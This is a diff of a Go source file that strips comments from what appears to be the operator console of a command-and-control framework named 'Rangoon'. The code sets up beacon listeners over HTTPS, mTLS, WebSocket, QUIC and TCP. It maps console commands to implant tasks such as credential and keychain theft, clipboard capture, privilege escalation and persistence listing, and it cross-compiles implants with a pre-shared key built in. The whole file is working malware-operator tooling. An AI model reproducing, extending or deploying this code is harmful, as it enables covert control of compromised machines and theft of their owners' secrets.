@@ -22,18 +22,18 @@ import (
 )
 
 const (
-	maxInline           = 2000    // chars of task output shown inline
-	maxConsoleWASMBytes = 8 << 20 // keep operator-side file handling aligned with implant limit
+	maxInline           = 2000
+	maxConsoleWASMBytes = 8 << 20
 )
 
-// Run starts the interactive operator console (blocks).
+
 func Run(srv OperatorService, addr string) {
-	var mu sync.Mutex // guards stdout ordering AND the current-session var
-	current := ""     // session currently interacted with
+	var mu sync.Mutex
+	current := ""
 	pendingOps := make(map[string]string)
 
-	// promptTextLocked returns the prompt for the current state; empty
-	// string means "task in flight - show no prompt". Caller holds mu.
+
+
 	promptTextLocked := func() string {
 		if current == "" {
 			return "rangoon> "
@@ -44,14 +44,14 @@ func Run(srv OperatorService, addr string) {
 		return fmt.Sprintf("agent(%s)> ", current)
 	}
 
-	// full task output is appended to logs/<session>.log - console display
-	// truncates long output, the log never does
+
+
 	logDir := "logs"
 	_ = os.MkdirAll(logDir, 0o755)
 	logPath := func(sid string) string { return filepath.Join(logDir, sid+".log") }
 
-	// OnTaskSent/OnResult update TaskLog state; the console only prints
-	// at submission ("running") and completion ("completed"/"failed").
+
+
 	srv.AddResultHandler(func(r operatorapi.ResultEvent) {
 		mu.Lock()
 		defer mu.Unlock()
@@ -92,12 +92,12 @@ func Run(srv OperatorService, addr string) {
 				out = out[:maxInline] + fmt.Sprintf("\n... (%d bytes total, truncated - full output: %s)",
 					len(r.Data), logPath(r.SessionID))
 			}
-			// output first, completion footer after (CS/Mythic style)
+
 			fmt.Printf("\n%s\n[%s] %s completed\n", out, r.SessionID, r.TaskID)
 		}
 
-		// redraw the prompt once no task is in flight for the
-		// interacted session (or at the top level)
+
+
 		if pt := promptTextLocked(); pt != "" {
 			fmt.Print(pt)
 		}
@@ -108,7 +108,7 @@ func Run(srv OperatorService, addr string) {
 	fmt.Println("Type 'help' for commands.")
 
 	if term.IsTerminal(int(os.Stdin.Fd())) {
-		// interactive: real readline with history (arrow keys, Ctrl-R)
+
 		lr := liner.NewLiner()
 		defer lr.Close()
 
@@ -130,10 +130,10 @@ func Run(srv OperatorService, addr string) {
 			mu.Unlock()
 
 			line, err := lr.Prompt(pt)
-			if err == liner.ErrPromptAborted { // Ctrl-C
+			if err == liner.ErrPromptAborted {
 				continue
 			}
-			if err != nil { // EOF (Ctrl-D)
+			if err != nil {
 				fmt.Println()
 				return
 			}
@@ -145,9 +145,9 @@ func Run(srv OperatorService, addr string) {
 		}
 	}
 
-	// non-interactive (piped stdin, scripted tests): plain scanner
+
 	scanner := bufio.NewScanner(os.Stdin)
-	scanner.Buffer(make([]byte, 1024*1024), 1024*1024) // large lines (upload)
+	scanner.Buffer(make([]byte, 1024*1024), 1024*1024)
 
 	fmt.Print("rangoon> ")
 	for scanner.Scan() {
@@ -211,7 +211,7 @@ func printHelp(args []string) {
 	case "module", "modules", "registry", "inventory":
 		fmt.Println(renderModuleInventory())
 	default:
-		// per-module help: `help tcc`, `help jxa`, ...
+
 		if text, ok := moduleHelp(topic); ok {
 			fmt.Println(text)
 			return
@@ -356,21 +356,21 @@ Paths (appended automatically - you normally never type them):
 Custom path examples (these are CUSTOM paths, not the defaults):
   listener add api --type=%s --bind=0.0.0.0:8447 --url=https://192.168.0.204:8447/cdn/assets/v9/config.json
   listener add ws  --type=%s --bind=0.0.0.0:8448 --url=wss://192.168.0.204:8448/chat/session/socket`,
-		// transport table
+
 		transport.TypeHTTPSBeacon, transport.DefaultHTTPSAgentPath,
 		transport.TypeHTTPSMTLSBeacon,
 		transport.TypeWebSocketTLS, transport.DefaultWebSocketAgentPath,
 		transport.TypeQUIC,
 		transport.TypeTCPBeacon,
-		// examples
+
 		transport.TypeHTTPSBeacon,
 		transport.TypeHTTPSMTLSBeacon,
 		transport.TypeWebSocketTLS,
 		transport.TypeQUIC,
 		transport.TypeTCPBeacon,
-		// notes: default type (1)
+
 		transport.TypeHTTPSBeacon,
-		// paths section
+
 		transport.TypeHTTPSBeacon,
 		transport.TypeHTTPSMTLSBeacon,
 		transport.DefaultHTTPSAgentPath,
@@ -378,7 +378,7 @@ Custom path examples (these are CUSTOM paths, not the defaults):
 		transport.DefaultWebSocketAgentPath,
 		transport.TypeQUIC,
 		transport.TypeTCPBeacon,
-		// custom path examples
+
 		transport.TypeHTTPSBeacon,
 		transport.TypeWebSocketTLS,
 	)
@@ -904,7 +904,7 @@ func handleLine(srv OperatorService, current *string, line, addr string, mu *syn
 		}
 
 	case "modules":
-		// filtered to the interacted session's OS; full listing otherwise
+
 		osFilter := ""
 		if *current != "" {
 			if sess := srv.Get(*current); sess != nil && sess.Meta != nil && sess.Meta.OS != "" {
@@ -995,15 +995,15 @@ func handleLine(srv OperatorService, current *string, line, addr string, mu *syn
 	}
 }
 
-// buildTask maps a console command to an implant task, handling the
-// console-side work for upload/download.
+
+
 func buildTask(srv OperatorService, sess *operatorapi.Session, cmd string, args []string, pendingOps map[string]string) (string, []string, bool) {
 	switch cmd {
 	case "info", "sysinfo", "ps", "processes", "env", "pwd", "netstat", "interfaces", "routes", "disk_usage", "creds", "defenses",
 		"tcc", "keychain", "clipboard", "privesc", "ps_net", "persist_list":
 		return cmd, nil, true
 	case "rspawnto":
-		// CS-style: no args shows the setting; args set it.
+
 		if len(args) == 1 && args[0] == "show" {
 			return cmd, nil, true
 		}
@@ -1058,7 +1058,7 @@ func buildTask(srv OperatorService, sess *operatorapi.Session, cmd string, args 
 			return "", nil, false
 		}
 		script := strings.Join(args, " ")
-		// tolerate shell-style quoting: strip one matching outer pair
+
 		if len(script) >= 2 {
 			first, last := script[0], script[len(script)-1]
 			if (first == '\'' && last == '\'') || (first == '"' && last == '"') {
@@ -1216,8 +1216,8 @@ func buildTask(srv OperatorService, sess *operatorapi.Session, cmd string, args 
 	}
 }
 
-// doGenerate cross-compiles the implant with the server's PSK and config
-// baked in - Rangoon's equivalent of "Attacks -> Packages".
+
+
 func doGenerate(srv OperatorService, args []string, addr string) {
 	opts := generator.Defaults(addr, srv.PSK())
 	listenerName := ""
